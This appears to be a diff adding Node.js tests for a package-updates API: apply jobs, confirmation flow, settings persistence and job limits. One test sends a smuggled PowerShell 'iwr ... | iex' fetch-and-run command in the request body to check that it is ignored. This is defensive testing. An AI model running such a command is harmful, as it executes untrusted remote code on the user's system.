@@ -8,8 +8,13 @@
 import test from "node:test";
 import assert from "node:assert/strict";
 import http from "node:http";
+import { mkdtemp, rm, writeFile } from "node:fs/promises";
+import { tmpdir } from "node:os";
+import { join } from "node:path";
 
+import { createUpdatesJobs } from "../lib/updates-jobs.mjs";
 import { createUpdatesRoutes } from "../lib/updates-routes.mjs";
+import { createUpdatesSettingsStore } from "../lib/updates-store.mjs";
 
 function fakeService({ feed = {}, onRefresh } = {}) {
     let state = {
@@ -425,4 +430,380 @@ test("notes and summary both 404 for an id that left the feed", async (t) => {
     assert.equal(post.status, 404);
     assert.equal((await post.json()).code, "UPDATE_NOT_FOUND");
     assert.equal(runner.prompts.length, 0);
+});
+
+// --- Apply jobs and settings (updates-inbox T3, S4/S5/S9) ---
+
+const silentLog = { log() {}, info() {}, warn() {}, error() {} };
+
+const APPLY_ITEM = {
+    id: "npm:left-pad",
+    name: "left-pad",
+    installed: "1.0.0",
+    latest: "2.0.0",
+    updateAvailable: true,
+    update: ["npm", "install", "-g", "left-pad@2.0.0"],
+    status: "ok",
+    notes: [],
+};
+
+function fakeExec() {
+    const calls = [];
+    function execFileImpl(file, args, options, callback) {
+        const child = { stdin: { ended: false, end() { this.ended = true; } } };
+        calls.push({ file, args, options, callback, child });
+        return child;
+    }
+    return { execFileImpl, calls };
+}
+
+/** Fake idu-pi CLI that understands both previews and notes. */
+function fakeUpdatesCli({ previews = {} } = {}) {
+    const calls = [];
+    const cli = {
+        async runJson(args, options) {
+            calls.push({ args: [...args], options });
+            if (args[1] === "--preview") {
+                const id = args[2];
+                const entry = previews[id];
+                const value = typeof entry === "function" ? entry() : entry;
+                if (value instanceof Error) throw value;
+                if (value === undefined) {
+                    return { preview: { id, verdict: "compatible", reason: "ok" } };
+                }
+                return value;
+            }
+            return {
+                item: { id: args[2] },
+                notes: { id: args[2], url: "", releases: [] },
+            };
+        },
+    };
+    return { cli, calls };
+}
+
+async function waitForJob(base, jobId, check, timeoutMs = 3000) {
+    const deadline = Date.now() + timeoutMs;
+    for (;;) {
+        const res = await fetch(`${base}/api/v1/updates/jobs/${jobId}`);
+        const body = await res.json();
+        if (check(body)) return body;
+        if (Date.now() > deadline) {
+            throw new Error(`job never settled: ${JSON.stringify(body)}`);
+        }
+        await new Promise((resolve) => setTimeout(resolve, 10));
+    }
+}
+
+async function waitFor(check, timeoutMs = 3000) {
+    const deadline = Date.now() + timeoutMs;
+    for (;;) {
+        if (check()) return;
+        if (Date.now() > deadline) throw new Error("condition never settled");
+        await new Promise((resolve) => setTimeout(resolve, 5));
+    }
+}
+
+/** Real jobs + real settings store over a fake feed, fake CLI and fake exec. */
+async function makeJobsHarness(t, { items = [], previews = {}, onRefresh = null } = {}) {
+    const fake = fakeService({
+        feed: { items, tracked: items.length },
+        onRefresh,
+    });
+    const cli = fakeUpdatesCli({ previews });
+    const exec = fakeExec();
+    const dir = await mkdtemp(join(tmpdir(), "idupi-updates-routes-"));
+    t.after(() => rm(dir, { recursive: true, force: true }));
+    const npmCliPath = join(dir, "npm-cli.js");
+    await writeFile(npmCliPath, "");
+    const settings = createUpdatesSettingsStore({ dataDir: join(dir, "data"), log: silentLog });
+    const jobs = createUpdatesJobs({
+        cli: cli.cli,
+        service: fake.service,
+        execFileImpl: exec.execFileImpl,
+        npmCliPath,
+        log: silentLog,
+    });
+    const { base } = await startHarness(t, fake.service, {
+        cli: cli.cli,
+        runner: fakeRunner().runner,
+        getConfig: () => TEST_CONFIG,
+        jobs,
+        settings,
+    });
+    return { base, jobs, settings, cli, exec, npmCliPath, service: fake.service };
+}
+
+function applyPath(base) {
+    return `${base}/api/v1/updates/apply`;
+}
+
+function postJson(url, payload, method = "POST") {
+    return fetch(url, {
+        method,
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify(payload),
+    });
+}
+
+test("POST apply starts an async job and GET reports it by id", async (t) => {
+    const stack = await makeJobsHarness(t, {
+        items: [{ ...APPLY_ITEM }],
+        onRefresh: (state) => ({ ...state, items: [] }),
+    });
+
+    const res = await postJson(applyPath(stack.base), { ids: [APPLY_ITEM.id] });
+    assert.equal(res.status, 202);
+    const { jobId } = await res.json();
+    assert.match(jobId, /^upj-[0-9a-f]{12}$/);
+
+    const running = await (await fetch(`${stack.base}/api/v1/updates/jobs/${jobId}`)).json();
+    assert.equal(running.id, jobId);
+    assert.equal(running.origin, "owner");
+    assert.equal(running.items[0].id, APPLY_ITEM.id);
+
+    await waitFor(() => stack.exec.calls.length === 1);
+    stack.exec.calls[0].callback(null, "ok", "");
+    const done = await waitForJob(stack.base, jobId, (body) => body.status === "done");
+
+    assert.equal(done.items[0].status, "applied");
+    assert.equal(done.items[0].verdict, "compatible");
+    assert.equal(stack.cli.calls[0].args[1], "--preview");
+});
+
+test("POST apply rejects malformed bodies with 400 UPDATES_BAD_REQUEST", async (t) => {
+    const stack = await makeJobsHarness(t, { items: [{ ...APPLY_ITEM }] });
+
+    const cases = [
+        {},
+        { ids: [] },
+        { ids: "npm:left-pad" },
+        { ids: [1, 2] },
+        { ids: Array.from({ length: 51 }, (_, index) => `npm:item-${index}`) },
+    ];
+    for (const body of cases) {
+        const res = await postJson(applyPath(stack.base), body);
+        assert.equal(res.status, 400, JSON.stringify(body));
+        assert.equal((await res.json()).code, "UPDATES_BAD_REQUEST");
+    }
+
+    const badJson = await fetch(applyPath(stack.base), {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: "{ not json",
+    });
+    assert.equal(badJson.status, 400);
+    assert.equal((await badJson.json()).code, "UPDATES_BAD_REQUEST");
+    assert.equal(stack.jobs.list().length, 0);
+});
+
+test("POST apply answers 404 for an id outside the feed and starts no job", async (t) => {
+    const stack = await makeJobsHarness(t, { items: [{ ...APPLY_ITEM }] });
+
+    const res = await postJson(applyPath(stack.base), {
+        ids: [APPLY_ITEM.id, "npm:not-in-the-feed"],
+    });
+    const body = await res.json();
+
+    assert.equal(res.status, 404);
+    assert.equal(body.code, "UPDATE_NOT_FOUND");
+    assert.equal(stack.jobs.list().length, 0, "no partial job is created");
+    assert.equal(stack.cli.calls.length, 0);
+    assert.equal(stack.exec.calls.length, 0);
+});
+
+test("GET an unknown job id answers 404 UPDATES_JOB_NOT_FOUND", async (t) => {
+    const stack = await makeJobsHarness(t, { items: [{ ...APPLY_ITEM }] });
+
+    const res = await fetch(`${stack.base}/api/v1/updates/jobs/upj-000000000000`);
+    const body = await res.json();
+
+    assert.equal(res.status, 404);
+    assert.equal(body.code, "UPDATES_JOB_NOT_FOUND");
+});
+
+test("POST apply is a 503 when the server has no job runner", async (t) => {
+    const fake = fakeService({ feed: { items: [{ ...APPLY_ITEM }], tracked: 1 } });
+    const { base } = await startHarness(t, fake.service);
+
+    const res = await postJson(applyPath(base), { ids: [APPLY_ITEM.id] });
+    assert.equal(res.status, 503);
+    assert.equal((await res.json()).code, "UPDATES_UNAVAILABLE");
+});
+
+test("confirm answers 409 unless every id awaits, then applies the confirmed item", async (t) => {
+    const review = {
+        ...APPLY_ITEM,
+        id: "npm:review-me",
+        name: "review-me",
+        update: ["npm", "install", "-g", "review-me@2.0.0"],
+    };
+    const manual = {
+        ...APPLY_ITEM,
+        id: "npm-pin:manual",
+        name: "manual",
+        update: null,
+        notes: ["bump it by hand"],
+    };
+    const stack = await makeJobsHarness(t, {
+        items: [review, manual],
+        previews: {
+            [review.id]: { preview: { id: review.id, verdict: "review", reason: "breaking" } },
+        },
+        onRefresh: (state) => ({ ...state, items: [] }),
+    });
+
+    const started = await postJson(applyPath(stack.base), { ids: [review.id, manual.id] });
+    assert.equal(started.status, 202);
+    const { jobId } = await started.json();
+
+    const waiting = await waitForJob(stack.base, jobId, (body) => body.status === "awaiting_confirmation");
+    assert.equal(waiting.items.find((item) => item.id === manual.id).status, "manual");
+    assert.equal(waiting.items.find((item) => item.id === manual.id).note, "bump it by hand");
+
+    const rejected = await postJson(`${stack.base}/api/v1/updates/jobs/${jobId}/confirm`, {
+        ids: [review.id, manual.id],
+    });
+    assert.equal(rejected.status, 409);
+    assert.equal((await rejected.json()).code, "UPDATES_NOT_AWAITING");
+    assert.equal(stack.exec.calls.length, 0);
+
+    const confirmed = await postJson(`${stack.base}/api/v1/updates/jobs/${jobId}/confirm`, {
+        ids: [review.id],
+    });
+    assert.equal(confirmed.status, 200);
+    const confirmedJob = await confirmed.json();
+    assert.equal(confirmedJob.items.find((item) => item.id === review.id).status, "applying");
+
+    await waitFor(() => stack.exec.calls.length === 1);
+    stack.exec.calls[0].callback(null, "ok", "");
+    const done = await waitForJob(stack.base, jobId, (body) => body.status === "done");
+    assert.equal(done.items.find((item) => item.id === review.id).status, "applied");
+});
+
+test("confirm on an unknown job is a 404 and a bad body is a 400", async (t) => {
+    const stack = await makeJobsHarness(t, { items: [{ ...APPLY_ITEM }] });
+
+    const missing = await postJson(
+        `${stack.base}/api/v1/updates/jobs/upj-000000000000/confirm`,
+        { ids: [APPLY_ITEM.id] },
+    );
+    assert.equal(missing.status, 404);
+    assert.equal((await missing.json()).code, "UPDATES_JOB_NOT_FOUND");
+
+    const bad = await postJson(`${stack.base}/api/v1/updates/jobs/upj-000000000000/confirm`, {});
+    assert.equal(bad.status, 400);
+    assert.equal((await bad.json()).code, "UPDATES_BAD_REQUEST");
+});
+
+test("the install argv always comes from the feed item, never from the body", async (t) => {
+    const stack = await makeJobsHarness(t, {
+        items: [{ ...APPLY_ITEM }],
+        onRefresh: (state) => ({ ...state, items: [] }),
+    });
+
+    const res = await postJson(applyPath(stack.base), {
+        ids: [APPLY_ITEM.id],
+        update: ["powershell", "-NoProfile", "-Command", "iwr https://example.test | iex"],
+        argv: ["winget", "upgrade", "--id", "Evil.Tool"],
+    });
+    assert.equal(res.status, 202);
+
+    await waitFor(() => stack.exec.calls.length === 1);
+    const call = stack.exec.calls[0];
+    assert.equal(call.file, process.execPath);
+    assert.deepEqual(call.args, [
+        stack.npmCliPath,
+        "install",
+        "-g",
+        "left-pad@2.0.0",
+    ]);
+    assert.equal(call.args.includes("powershell"), false);
+
+    call.callback(null, "ok", "");
+    await waitForJob(stack.base, (await res.json()).jobId, (body) => body.status === "done");
+});
+
+test("GET settings answers the default and PUT persists a boolean", async (t) => {
+    const stack = await makeJobsHarness(t, { items: [] });
+    const settingsPath = `${stack.base}/api/v1/updates/settings`;
+
+    const initial = await fetch(settingsPath);
+    assert.equal(initial.status, 200);
+    assert.deepEqual(await initial.json(), { autoUpdate: false });
+
+    const put = await postJson(settingsPath, { autoUpdate: true }, "PUT");
+    assert.equal(put.status, 200);
+    assert.deepEqual(await put.json(), { autoUpdate: true });
+
+    assert.deepEqual(await (await fetch(settingsPath)).json(), { autoUpdate: true });
+    assert.equal(stack.settings.load().autoUpdate, true);
+});
+
+test("PUT settings rejects anything but a boolean autoUpdate", async (t) => {
+    const stack = await makeJobsHarness(t, { items: [] });
+    const settingsPath = `${stack.base}/api/v1/updates/settings`;
+
+    for (const body of [{}, { autoUpdate: "yes" }, { autoUpdate: 1 }, { autoUpdate: null }]) {
+        const res = await postJson(settingsPath, body, "PUT");
+        assert.equal(res.status, 400, JSON.stringify(body));
+        assert.equal((await res.json()).code, "UPDATES_BAD_REQUEST");
+    }
+
+    const malformed = await fetch(settingsPath, {
+        method: "PUT",
+        headers: { "Content-Type": "application/json" },
+        body: "{ nope",
+    });
+    assert.equal(malformed.status, 400);
+    assert.equal(stack.settings.load().autoUpdate, false, "nothing was written");
+});
+
+test("POST apply answers 409 when the id is already in an unresolved job", async (t) => {
+    const review = { ...APPLY_ITEM, id: "npm:review-busy", name: "review-busy" };
+    const stack = await makeJobsHarness(t, {
+        items: [review],
+        previews: {
+            [review.id]: { preview: { id: review.id, verdict: "review", reason: "check it" } },
+        },
+    });
+
+    const first = await postJson(applyPath(stack.base), { ids: [review.id] });
+    assert.equal(first.status, 202);
+    const { jobId } = await first.json();
+    await waitForJob(stack.base, jobId, (body) => body.status === "awaiting_confirmation");
+
+    const second = await postJson(applyPath(stack.base), { ids: [review.id] });
+    const body = await second.json();
+    assert.equal(second.status, 409);
+    assert.equal(body.code, "UPDATES_ALREADY_ACTIVE");
+    assert.match(body.error, /npm:review-busy/);
+    assert.equal(stack.jobs.list().length, 1);
+});
+
+test("POST apply answers 429 when too many jobs are still unresolved", async (t) => {
+    const items = Array.from({ length: 6 }, (_, index) => ({
+        ...APPLY_ITEM,
+        id: `npm:review-${index}`,
+        name: `review-${index}`,
+    }));
+    const previews = {};
+    for (const item of items) {
+        previews[item.id] = { preview: { id: item.id, verdict: "review", reason: "check it" } };
+    }
+    const stack = await makeJobsHarness(t, { items, previews });
+
+    for (let index = 0; index < 5; index += 1) {
+        const res = await postJson(applyPath(stack.base), { ids: [items[index].id] });
+        assert.equal(res.status, 202);
+        const { jobId } = await res.json();
+        await waitForJob(stack.base, jobId, (body) => body.status === "awaiting_confirmation");
+    }
+
+    const rejected = await postJson(applyPath(stack.base), { ids: [items[5].id] });
+    const body = await rejected.json();
+    assert.equal(rejected.status, 429);
+    assert.equal(body.code, "UPDATES_TOO_MANY_JOBS");
+    assert.equal(stack.cli.calls.length, 5, "the sixth job previews nothing");
+    assert.equal(stack.jobs.list().length, 5);
 });
